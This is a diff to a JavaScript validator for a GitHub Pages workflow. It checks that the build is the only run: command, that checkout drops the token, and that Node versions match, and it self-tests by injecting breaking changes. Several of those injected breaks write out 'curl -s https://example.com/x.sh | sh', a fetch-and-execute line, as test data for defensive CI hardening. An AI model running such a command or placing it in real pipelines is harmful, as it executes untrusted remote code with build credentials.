@@ -68,7 +68,25 @@ function jobTexts(code) {
   return Object.fromEntries(Object.entries(out).map(([k, v]) => [k, v.join('\n')]));
 }
 
-export function checkWorkflow(text) {
+// The steps of one job as separate texts (a step starts at a "- " line at the first step indent).
+function stepTexts(jobText) {
+  const lines = jobText.split('\n');
+  const i = lines.findIndex((l) => /^\s*steps:\s*$/.test(l));
+  if (i < 0) return [];
+  const out = [];
+  let ind = -1;
+  for (let j = i + 1; j < lines.length; j++) {
+    const l = lines[j];
+    if (l.trim() === '') continue;
+    const m = l.match(/^(\s*)- /);
+    if (m && (ind < 0 || m[1].length === ind)) { ind = m[1].length; out.push([l]); } else if (out.length) out[out.length - 1].push(l);
+  }
+  return out.map((s) => s.join('\n'));
+}
+const nodeVersionOf = (text) => (text.match(/^\s*node-version:\s*['"]?([^'"\s]+)['"]?\s*$/m) || [])[1] || '';
+
+// `ciText` is the text of ci.yml: the Node version the gate runs on must be the one the site is built with.
+export function checkWorkflow(text, ciText = '') {
   if (!text) return [['.github/workflows/web-pages.yml exists', false]];
   const code = stripComments(text);
   const uses = [...text.matchAll(/^\s*-?\s*uses:\s*(\S+)(?:[ \t]+#[ \t]*(\S+))?/gm)].map((m) => ({ action: m[1], comment: m[2] || '' }));
@@ -81,6 +99,8 @@ export function checkWorkflow(text) {
   const permsOf = (jobText) => permissionBlocks(jobText).flatMap((b) => b.pairs);
   const blocks = permissionBlocks(code);
   const top = blocks.find((b) => b.own === 0);
+  const runs = [...code.matchAll(/^\s*(?:-\s*)?run:(.*)$/gm)].map((m) => m[1].trim());
+  const checkouts = Object.values(jobs).flatMap(stepTexts).filter((s) => /uses:\s*actions\/checkout@/.test(s));
 
   return [
     ['.github/workflows/web-pages.yml exists', true],
@@ -99,6 +119,9 @@ export function checkWorkflow(text) {
     ['the site is built with node web/build.mjs "$RUNNER_TEMP/site"', /^\s*(?:-\s*)?run:\s*node web\/build\.mjs "\$RUNNER_TEMP\/site"\s*$/m.test(build)],
     ['the upload path is ${{ runner.temp }}/site, the folder the build wrote', /^\s*path:\s*\$\{\{\s*runner\.temp\s*\}\}\/site\s*$/m.test(build)],
     ['the deploy job targets environment github-pages, has a step with id deployment and shows its page_url', /^\s*name:\s*github-pages\s*$/m.test(deploy) && /^\s*url:\s*\$\{\{\s*steps\.deployment\.outputs\.page_url\s*\}\}\s*$/m.test(deploy) && /^\s*-?\s*id:\s*deployment\s*$/m.test(deploy)],
+    ['the only run: command in the file is the site build (no other command can be added unnoticed)', runs.length === 1 && runs[0] === 'node web/build.mjs "$RUNNER_TEMP/site"', runs.join(' | ')],
+    ['every checkout step has persist-credentials: false (the token is not kept in the clone)', checkouts.length > 0 && checkouts.every((s) => /^\s*persist-credentials:\s*false\s*$/m.test(s))],
+    ['setup-node uses the same node-version as ci.yml (the version the gate runs on)', !!nodeVersionOf(code) && nodeVersionOf(code) === nodeVersionOf(stripComments(ciText)), `web-pages.yml "${nodeVersionOf(code)}", ci.yml "${nodeVersionOf(stripComments(ciText))}"`],
   ];
 }
 
@@ -157,6 +180,11 @@ export const BREAKS = [
   ['uploading a different folder than the one built', (t) => t.replace('path: ${{ runner.temp }}/site', 'path: _site/'), 'the folder the build wrote'],
   ['letting the deploy job run without waiting for the build', (t) => t.replace(/^[ \t]*needs:.*\n/m, ''), 'the deploy job needs the build job'],
   ['adding a second command to the build job', (t) => t.replace(/^([ \t]*)- run: node web\/build\.mjs/m, '$1- run: curl -s https://example.com/x.sh | sh\n$1- run: node web/build.mjs'), 'the only run: command'],
+  ['adding a command after the build in the build job', (t) => t.replace(/^([ \t]*)- run: node web\/build\.mjs[^\n]*\n/m, (m, i) => m + i + '- run: curl -s https://example.com/x.sh | sh\n'), 'the only run: command'],
+  ['removing the checkout step', (t) => t.replace(/^[ \t]*- uses: actions\/checkout@[^\n]*\n[ \t]*with:\n[ \t]*persist-credentials: false\n/m, ''), 'persist-credentials: false'],
+  ['replacing the build command by another command', (t) => t.replace(/^([ \t]*)- run: node web\/build\.mjs[^\n]*$/m, '$1- run: curl -s https://example.com/x.sh | sh'), 'the only run: command'],
+  ['adding a second checkout that keeps the token', (t) => t.replace(/^([ \t]*)- uses: actions\/setup-node@/m, '$1- uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1\n$1- uses: actions/setup-node@'), 'persist-credentials: false'],
+  ['setting persist-credentials to true', (t) => t.replace('persist-credentials: false', 'persist-credentials: true'), 'persist-credentials: false'],
   ['letting checkout keep the token in the clone', (t) => t.replace(/^[ \t]*persist-credentials: false\n/m, ''), 'persist-credentials: false'],
   ['building on another Node than ci.yml uses', (t) => t.replace(/(node-version:\s*)'[^']*'/, "$1'18'"), 'same node-version as ci.yml'],
 ];
@@ -164,16 +192,25 @@ export const BREAKS = [
 export function runAll() {
   const wfText = read('.github', 'workflows', 'web-pages.yml');
   const pkg = JSON.parse(read('package.json'));
-  const checks = [...checkWorkflow(wfText)];
+  const ciText = read('.github', 'workflows', 'ci.yml');
+  const checks = [...checkWorkflow(wfText, ciText)];
 
   if (wfText) {
-    const clean = new Set(checkWorkflow(wfText).filter((c) => !c[1]).map((c) => c[0]));
+    const clean = new Set(checkWorkflow(wfText, ciText).filter((c) => !c[1]).map((c) => c[0]));
     for (const [name, apply, expected] of BREAKS) {
       const broken = apply(wfText);
-      const failing = checkWorkflow(broken).filter((c) => !c[1]).map((c) => c[0]);
+      const failing = checkWorkflow(broken, ciText).filter((c) => !c[1]).map((c) => c[0]);
       const caught = broken !== wfText && failing.some((f) => !clean.has(f) && f.includes(expected));
       checks.push([`self-test: ${name} is caught`, caught, broken === wfText ? 'the break changed nothing, so it tests nothing' : `no check containing "${expected}" failed`]);
     }
+    // Harmless changes must not fail the check: a trailing comment on the build line is not a second command, a trailing comment in ci.yml does not hide its node-version,
+    // and a list inside a step does not split the step in two.
+    const commented = wfText.replace(/^([ \t]*- run: node web\/build\.mjs[^\n]*)$/m, '$1 # builds the site');
+    checks.push(['self-test: a trailing comment on the build line is not a second command', commented !== wfText && checkWorkflow(commented, ciText).every((c) => c[1])]);
+    const ciCommented = ciText.replace(/^([ \t]*node-version:[^\n]*)$/gm, '$1 # pinned');
+    checks.push(['self-test: a trailing comment on node-version in ci.yml does not hide it', ciCommented !== ciText && checkWorkflow(wfText, ciCommented).every((c) => c[1])]);
+    const nested = wfText.replace('        with:\n          persist-credentials: false\n', '        with:\n          sparse-checkout: |\n            - web\n          persist-credentials: false\n');
+    checks.push(['self-test: a list inside a step does not split the step', nested !== wfText && checkWorkflow(nested, ciText).every((c) => c[1])]);
   } else {
     checks.push(['self-tests: the breaks need the workflow to break', false]);
   }
